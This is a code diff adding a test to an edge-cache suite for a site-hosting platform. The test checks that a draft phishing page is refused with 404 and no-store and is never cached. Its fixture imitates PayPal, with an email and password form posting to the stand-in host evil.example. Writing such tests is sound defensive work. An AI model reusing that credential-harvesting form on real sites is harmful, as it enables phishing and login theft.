@@ -240,6 +240,30 @@ describe('edge cache', () => {
     expect(cache.stored.size).toBe(before);
   });
 
+  it('refuses an unsafe draft every time it is asked for, and sends the bare domain home', async () => {
+    const { core, env, site } = await world();
+    await core.writeDraft(site.id, [
+      {
+        path: 'index.html',
+        content: enc(
+          page(
+            'PayPal',
+            '<h1>PayPal</h1><form action="https://evil.example/x"><input type="email"><input type="password"></form>',
+          ),
+        ),
+      },
+    ]);
+    const label = await core.previewLabel(site.id);
+    for (let n = 0; n < 2; n++) {
+      const res = await handleFetch(new Request(`https://${label}.sites.test/`), env);
+      expect(res.status).toBe(404);
+      expect(res.headers.get('cache-control')).toBe('no-store');
+    }
+    const home = await handleFetch(new Request('https://sites.test/__edge/x'), env);
+    expect(home.status).toBe(302);
+    expect(cache.stored.size).toBe(0);
+  });
+
   it('does not keep a page of a site that changed while it was made', async () => {
     const { get, put, core, site, blobs } = await world();
     const read = blobs.get.bind(blobs);
